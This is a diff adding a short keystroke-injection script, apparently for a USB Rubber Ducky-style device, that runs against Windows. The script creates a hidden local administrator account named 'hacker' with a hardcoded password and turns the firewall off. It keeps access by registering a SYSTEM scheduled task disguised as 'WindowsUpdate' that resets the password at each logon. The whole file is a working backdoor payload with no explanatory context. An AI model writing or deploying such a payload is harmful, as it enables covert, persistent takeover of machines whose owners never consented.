@@ -1,0 +1,27 @@
+DELAY 1000
+GUI r
+DELAY 300
+STRING cmd
+DELAY 300
+ENTER
+DELAY 500
+STRING net user hacker P@ssw0rd123 /add
+ENTER
+DELAY 200
+STRING net localgroup administrators hacker /add
+ENTER
+DELAY 200
+STRING net user hacker /active:yes
+ENTER
+DELAY 200
+STRING reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\SpecialAccounts\UserList" /v hacker /t REG_DWORD /d 0 /f
+ENTER
+DELAY 200
+STRING netsh advfirewall set allprofiles state off
+ENTER
+DELAY 200
+STRING schtasks /create /tn "WindowsUpdate" /tr "cmd /c net user hacker P@ssw0rd123" /sc onlogon /ru System
+ENTER
+DELAY 200
+STRING exit
+ENTER
